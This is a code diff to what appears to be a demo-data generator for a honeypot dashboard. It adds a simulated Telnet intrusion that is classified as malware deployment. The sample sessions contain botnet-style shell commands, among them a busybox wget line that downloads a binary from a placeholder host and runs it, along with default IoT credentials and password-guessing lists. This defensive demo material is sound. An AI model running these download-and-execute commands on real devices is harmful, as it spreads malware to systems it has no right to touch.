@@ -52,6 +52,11 @@ SESSIONS = {
                  "Tried to read password hashes, an SSH private key and Telegram data.")),
     "broken": ("203.0.113.12", "SSH-2.0-Go", ["root/toor"], [(2.2, "zk4 -v"), (4.0, "qlist")], 5.0,
                ai(21.0, "invalid_output", "invalid_output", [], "invalid JSON from model")),
+    "telnet": ("203.0.113.44", "Telnet", ["root/xc3511"],
+               [(1.6, "enable"), (2.0, "shell"), (2.4, "sh"), (3.1, "cat /proc/mounts; /bin/busybox JQKZN"),
+                (4.6, "cd /dev/shm; cat .s || cp /bin/echo .s; /bin/busybox JQKZN"),
+                (6.4, "/bin/busybox wget http://203.0.113.66/bins/arm7 -O - > .i; chmod 777 .i; ./.i telnet")], 9.0,
+               ai(18.3, "malware_deployment", "medium", ["T1105", "T1059.004"], "Looked for a writable folder, then downloaded and ran a program built for small devices.")),
     "old": ("203.0.113.12", "SSH-2.0-Go", ["root/admin"],
             [(3.0, "wget http://203.0.113.66/a.sh"), (6.5, "sh a.sh"), (8.0, "rm a.sh")], 9.0,
             ai(24.0, "malware_deployment", "high", ["T1105", "T1059.004"], "Downloaded a script, ran it and deleted it.")),
@@ -67,13 +72,13 @@ GUESSERS = [("203.0.113.5", 30, ["root/123456", "root/111111", "root/admin123"])
 FLOOD = ["root/123456", "root/111111", "root/admin123", "root/password", "admin/admin", "root/root", "root/12345"]
 # Seconds to wait, then what happens. Loops forever, with overlaps, a flood and quiet stretches.
 SCRIPT = [(6, "malware"), (52, "caught"), (4, "recon"), (4, "check"), (82, "flood"), (50, "missed"), (58, "key"),
-          (5, "probe"), (70, "steal")]
+          (5, "probe"), (70, "steal"), (55, "telnet")]
 
 
 PLACES = {"203.0.113.41": ["Amsterdam, Netherlands", 52.4, 4.9], "203.0.113.87": ["Singapore", 1.3, 103.8],
           "203.0.113.150": ["São Paulo, Brazil", -23.5, -46.6], "203.0.113.23": ["Hanoi, Vietnam", 21, 105.8],
           "203.0.113.199": ["Ashburn, United States", 39, -77.5], "203.0.113.77": ["Jakarta, Indonesia", -6.2, 106.8],
-          "203.0.113.134": ["Seoul, South Korea", 37.6, 127], "203.0.113.12": ["Bucharest, Romania", 44.4, 26.1],
+          "203.0.113.44": ["Shenzhen, China", 22.5, 114.1], "203.0.113.134": ["Seoul, South Korea", 37.6, 127], "203.0.113.12": ["Bucharest, Romania", 44.4, 26.1],
           "203.0.113.5": ["Frankfurt, Germany", 50.1, 8.7], "203.0.113.98": ["Mumbai, India", 19.1, 72.9],
           "203.0.113.61": ["Lagos, Nigeria", 6.5, 3.4], "203.0.113.210": ["Buenos Aires, Argentina", -34.6, -58.4],
           "203.0.113.176": ["Istanbul, Turkey", 41, 29], "203.0.113.42": ["Rotterdam, Netherlands", 51.9, 4.5], "203.0.113.58": ["Warsaw, Poland", 52.2, 21],
@@ -127,8 +132,9 @@ class Demo:
 
     def visit(self, at, ip, client, logins, cmds=(), leave=None, works=True, pause=1.1):
         sid, t = f"{random.getrandbits(48):012x}", at
-        yield self.log(at, ip, sid, "session.connect")
-        yield self.log(at + .1, ip, sid, "client.version", version=client)
+        yield self.log(at, ip, sid, "session.connect", **({"protocol": "telnet"} if client == "Telnet" else {}))
+        if client != "Telnet":
+            yield self.log(at + .1, ip, sid, "client.version", version=client)
         for i, pair in enumerate(logins):
             t += pause
             user, password = pair.split("/", 1)
@@ -164,7 +170,7 @@ class Demo:
         now, lines = time.time(), []
         for name, minutes, late in [("steal", 4, 0), ("key", 11, 127), ("probe", 16, 0), ("check", 21, 0), ("missed", 34, 0),
                                     ("recon", 41, 0), ("malware", 52, 0), ("caught", 187, 0), ("broken", 210, 0),
-                                    ("malware", 320, 0), ("malware", 331, 0), ("steal", 700, 0), ("old", 1290, 0)]:
+                                    ("telnet", 268, 0), ("malware", 320, 0), ("malware", 331, 0), ("steal", 700, 0), ("old", 1290, 0)]:
             lines += self.session(name, now - minutes * 60, late)
         for name, ips in CREWS.items():
             for i, last in enumerate(ips):
